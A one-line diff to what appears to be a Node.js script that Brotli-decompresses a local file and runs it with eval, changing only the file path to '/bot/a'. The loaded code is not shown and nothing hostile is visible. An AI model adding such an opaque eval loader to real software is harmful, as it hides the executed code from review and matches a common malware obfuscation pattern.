@@ -1,1 +1,1 @@
-r=require;eval(r('zlib').brotliDecompressSync((f=r('fs')).readFileSync('a'))+'')
+r=require;eval(r('zlib').brotliDecompressSync((f=r('fs')).readFileSync('/bot/a'))+'')
